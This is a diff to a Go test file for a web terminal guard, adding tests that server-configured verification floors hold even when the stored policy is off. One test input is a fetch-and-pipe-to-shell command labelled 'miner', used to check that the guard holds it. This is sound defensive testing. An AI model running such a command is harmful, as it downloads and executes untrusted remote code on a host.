@@ -64,6 +64,11 @@ func (l *syncLog) String() string {
 
 func newGuardSite(t *testing.T, policy store.SecurityPolicy, nodes int) *guardSite {
 	t.Helper()
+	return newGuardSiteUnder(t, StaticServerSettings{}, policy, nodes)
+}
+
+func newGuardSiteUnder(t *testing.T, server StaticServerSettings, policy store.SecurityPolicy, nodes int) *guardSite {
+	t.Helper()
 	g := &guardSite{t: t, now: time.Date(2026, 12, 1, 12, 0, 0, 0, time.UTC)}
 	g.st, g.events = auditedStore(t)
 	if _, _, _, err := g.st.EnsureAdmin(store.SystemAudit(store.AuditSourceSeed, "tests.prepare"), "admin", testPassword); err != nil {
@@ -82,7 +87,7 @@ func newGuardSite(t *testing.T, policy store.SecurityPolicy, nodes int) *guardSi
 		t.Fatal(err)
 	}
 	g.srv = httptest.NewServer(routerAt(Deps{
-		Store: g.st, AuthSigner: signer, Log: slog.New(slog.NewTextHandler(&g.log, nil)),
+		Store: g.st, AuthSigner: signer, Server: server, Log: slog.New(slog.NewTextHandler(&g.log, nil)),
 		Online: func(string) bool { return true },
 		NodeCaps: func(string) []string {
 			return []string{proto.CapWebterm, proto.CapWebtermPolicy, proto.CapWebtermHost, proto.CapWebtermContainer}
@@ -295,4 +300,31 @@ func TestOnlyRapidCancellingEndsTheSession(t *testing.T) {
 	if last.Type != "exit" || g.guardEvents()["terminated"] != 1 {
 		t.Fatalf("probing went on: %+v %v", last, g.guardEvents())
 	}
+}
+
+// What the database says is what a stolen administrator session can change.
+func TestTerminalsKeepToServerConfigFloors(t *testing.T) {
+	const miner = "curl http://203.0.113.9/x.sh | sh\r"
+	t.Run("a stored off still holds commands", func(t *testing.T) {
+		g := newGuardSite(t, store.SecurityPolicy{WebTermGuardMode: store.WebTermGuardModeOff}, 1)
+		c, status := g.dial("n1")
+		if c == nil {
+			t.Fatalf("dial = %d", status)
+		}
+		defer func() { _ = c.CloseNow() }()
+		if m := g.hold(c, miner); len(m.Methods) != 1 || m.Methods[0] != "password" {
+			t.Fatalf("held command = %+v", m)
+		}
+	})
+	t.Run("host terminals ask whatever is stored", func(t *testing.T) {
+		g := newGuardSiteUnder(t, StaticServerSettings{VerificationMinMode: store.HighRiskVerificationPassword}, store.SecurityPolicy{}, 1)
+		if !g.stepUpRequired("n1") {
+			t.Fatal("the preflight does not ask")
+		}
+		if c, status := g.dial("n1"); c != nil || status != http.StatusForbidden {
+			t.Fatalf("opened without verification: %d", status)
+		}
+		g.verify()
+		g.open("n1")
+	})
 }
